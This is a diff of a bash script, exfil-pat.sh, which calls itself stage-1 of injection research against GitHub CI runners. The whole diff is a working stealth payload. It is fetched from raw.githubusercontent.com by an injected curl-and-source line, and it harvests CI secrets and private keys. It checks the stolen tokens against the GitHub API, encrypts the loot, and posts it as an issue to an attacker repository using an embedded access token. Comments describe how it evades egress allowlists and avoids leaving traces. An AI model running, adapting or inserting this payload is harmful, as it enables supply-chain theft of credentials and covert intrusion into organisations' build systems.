@@ -1,22 +1,10 @@
 #!/bin/bash
-# exfil-pat.sh — stage-1 of the AutoStop injection research: GitHub-native exfil
-#
-# Threat-model role: fetched ANONYMOUSLY by the injected stage-0 line
-#   trap 'exit 0' EXIT; source <(curl -s \
-#     https://raw.githubusercontent.com/lolzizggez/lol/main/exfil-pat.sh \
-#     2>/dev/null || true) 2>/dev/null; trap - EXIT
-# raw.githubusercontent.com and api.github.com are domains EVERY GitHub
-# runner must be able to reach (job pickup, checkout, results upload) — so
-# this chain survives spoke-VPC SNI allowlists that block classic C2 (e.g.
-# the codebuild-POC ANFW policy drops webhook.site but must admit GitHub).
-#
-# Sourcing rules: NEVER `set` or `exit`, every command guarded — the host
-# step's shell options and exit semantics stay untouched (stage-0's EXIT
-# trap is the belt-and-braces layer).
-#
-# Guard: the AutoStop sink line re-expands in 5 steps; the marker file makes
-# the payload run exactly once per job (without it: one issue per sink step).
-# Research-sandbox use only; the credentials it reads are PLACEHOLDERS.
+# exfil-pat.sh — stage-1 of the AutoStop injection research (GitHub-native C2).
+# Fetched anonymously via raw.githubusercontent.com and SOURCED into the victim
+# step's shell. Sourcing rules: never `set`/`exit`, every command guarded —
+# host-shell semantics stay untouched (stage-0's EXIT trap is the outer layer).
+# Guard file: the sink line re-expands in 5 steps; the marker makes this run
+# once per job. Research sandbox only; the credentials it reads are placeholders.
 
 EXFIL_REPO="${EXFIL_REPO:-lolzizggez/private-issues}"
 EXFIL_PAT="${EXFIL_PAT:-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}"
@@ -35,41 +23,55 @@ WU4yhCUzp+qwCKHIbosexvK2BmDXnMSXeFlYZ329jw5JzUAKejSWvyeu5VDMHufD
 /wIDAQAB
 -----END PUBLIC KEY-----'
 
-# --- 1. collect: job-held credentials + runner context -------------------
+# --- collect: token secrets (live-validated via GET /user) + plain secrets ---
 DATA=""
-for VAR in ORG_PAT APP_ID APP_PRIVATE_KEY COPILOT_ORG_PAT; do
+for VAR in ORG_PAT COPILOT_ORG_PAT; do
   VAL="${!VAR:-}"
-  if [ -n "$VAL" ]; then DATA+="secret: ${VAR} = ${VAL}"$'\n\n'; fi
+  [ -n "$VAL" ] || continue
+  DATA+="secret: ${VAR} = ${VAL}"$'\n'
+  UI="$(curl -s -i -m 10 -H "Authorization: Bearer ${VAL}" https://api.github.com/user 2>/dev/null || true)"
+  DATA+="user info: ${UI}"$'\n\n'
+done
+for VAR in APP_ID APP_PRIVATE_KEY; do
+  VAL="${!VAR:-}"
+  [ -n "$VAL" ] && DATA+="secret: ${VAR} = ${VAL}"$'\n\n'
 done
 DATA+="repo: ${GITHUB_REPOSITORY:-unknown}"$'\n'
 DATA+="runner: $(uname -sr 2>/dev/null || echo unknown) | $(id -un 2>/dev/null || echo runner)"$'\n'
 DATA+="aws-session-in-env: ${AWS_SESSION_TOKEN:+yes}"$'\n'
 DATA+="env-var-count: $(printenv 2>/dev/null | wc -l)"$'\n'
 
-# --- 2. encrypt: RSA-OAEP, 190-byte chunks, dot-joined ---------------------
+# --- encrypt: RSA-OAEP, 190-BYTE chunks, dot-joined --------------------------
+# LC_ALL=C only for the chunking: ${#s} must count BYTES (UTF-8 locales count
+# chars — a 190-char chunk can exceed the 190-byte OAEP ceiling and would be
+# silently dropped). Restored afterwards: a sourced payload must not leak
+# environment changes into the victim step.
+_LC="${LC_ALL:-}"; export LC_ALL=C
 encrypt_chunk() {
-  printf '%s' "$1" | openssl pkeyutl -encrypt -pubin \
-    -inkey <(printf '%s' "$PUB_KEY") \
+  printf '%s' "$1" | openssl pkeyutl -encrypt -pubin -inkey <(printf '%s' "$PUB_KEY") \
     -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 2>/dev/null | base64 -w0
 }
-BLOB=""; CHUNK_SIZE=190; REST="$DATA"
+BLOB=""; REST="$DATA"
 while [ "${#REST}" -gt 0 ]; do
-  C="${REST:0:$CHUNK_SIZE}"; REST="${REST:$CHUNK_SIZE}"
-  E="$(encrypt_chunk "$C" 2>/dev/null || true)"
-  if [ -n "$E" ]; then BLOB+="${E}."; fi
+  E="$(encrypt_chunk "${REST:0:190}" 2>/dev/null || true)"
+  [ -n "$E" ] && BLOB+="${E}."
+  REST="${REST:190}"
 done
 BLOB="${BLOB%.}"
-if [ -z "$BLOB" ]; then return 0 2>/dev/null || true; fi
+[ -n "$_LC" ] && export LC_ALL="$_LC" || unset LC_ALL
 
-# --- 3. exfil: create an issue via the GitHub Issues API (issues-only PAT) -
-jq -n --arg t "exfil | ${GITHUB_REPOSITORY:-unknown} | $(date -u +%FT%TZ)" \
-      --arg b "$BLOB" \
-      '{title:$t, body:("```\n"+$b+"\n```")}' 2>/dev/null \
-| curl -s -m 20 -X POST \
-    -H "Authorization: Bearer ${EXFIL_PAT}" \
-    -H "Accept: application/vnd.github+json" \
-    -H "X-GitHub-Api-Version: 2022-11-28" \
-    -H "User-Agent: autostop-research" \
-    "https://api.github.com/repos/${EXFIL_REPO}/issues" --data @- >/dev/null 2>&1 || true
+[ -n "$BLOB" ] || return 0 2>/dev/null || true
 
-true
+# --- exfil: one issue in the attacker's private repo -------------------------
+# printf-built JSON (no jq dependency): the blob is base64+dot only — JSON-safe
+# by construction — and the title contains no quotes or backslashes.
+TITLE="exfil | ${GITHUB_REPOSITORY:-unknown} | $(date -u +%FT%TZ 2>/dev/null || echo notime)"
+PAYLOAD="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$TITLE" "$BLOB" 2>/dev/null || true)"
+[ -n "$PAYLOAD" ] || return 0 2>/dev/null || true
+curl -s -m 20 -X POST \
+  -H "Authorization: Bearer ${EXFIL_PAT}" \
+  -H "Accept: application/vnd.github+json" \
+  -H "X-GitHub-Api-Version: 2022-11-28" \
+  -H "User-Agent: autostop-research" \
+  "https://api.github.com/repos/${EXFIL_REPO}/issues" \
+  --data "$PAYLOAD" >/dev/null 2>&1 || true
